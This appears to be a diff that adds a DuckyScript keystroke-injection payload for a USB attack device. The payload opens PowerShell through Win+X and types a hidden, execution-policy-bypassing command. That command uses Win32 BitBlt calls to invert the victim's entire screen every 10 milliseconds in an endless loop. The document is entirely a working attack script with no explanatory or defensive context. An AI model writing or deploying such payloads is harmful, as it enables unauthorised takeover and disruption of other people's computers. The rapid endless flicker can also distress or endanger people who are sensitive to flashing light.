@@ -1,0 +1,7 @@
+DELAY 1000
+GUI x
+DELAY 300
+STRING i
+DELAY 3000
+STRING Start-Process powershell -WindowStyle Hidden -ArgumentList '-NoProfile -ExecutionPolicy Bypass -Command "Add-Type -TypeDefinition ''using System;using System.Runtime.InteropServices;public class I{[DllImport(\"user32.dll\")]public static extern IntPtr GetDC(IntPtr hWnd);[DllImport(\"user32.dll\")]public static extern int ReleaseDC(IntPtr hWnd, IntPtr hDC);[DllImport(\"gdi32.dll\")]public static extern bool BitBlt(IntPtr d,int xd,int yd,int w,int h,IntPtr s,int xs,int ys,int ro);public const int N=0x00330008;}'' | Out-Null; Add-Type -TypeDefinition ''using System;using System.Runtime.InteropServices;public class S{[DllImport(\"user32.dll\")]public static extern int GetSystemMetrics(int i);public const int X=0;public const int Y=1;}'' | Out-Null; $w=[S]::GetSystemMetrics([S]::X);$h=[S]::GetSystemMetrics([S]::Y);$d=[I]::GetDC([IntPtr]::Zero);try{while($true){[I]::BitBlt($d,0,0,$w,$h,$d,0,0,[I]::N);Start-Sleep -Milliseconds 10}}finally{if($d -ne [IntPtr]::Zero){[I]::ReleaseDC([IntPtr]::Zero,$d)}}"' ; exit
+ENTER
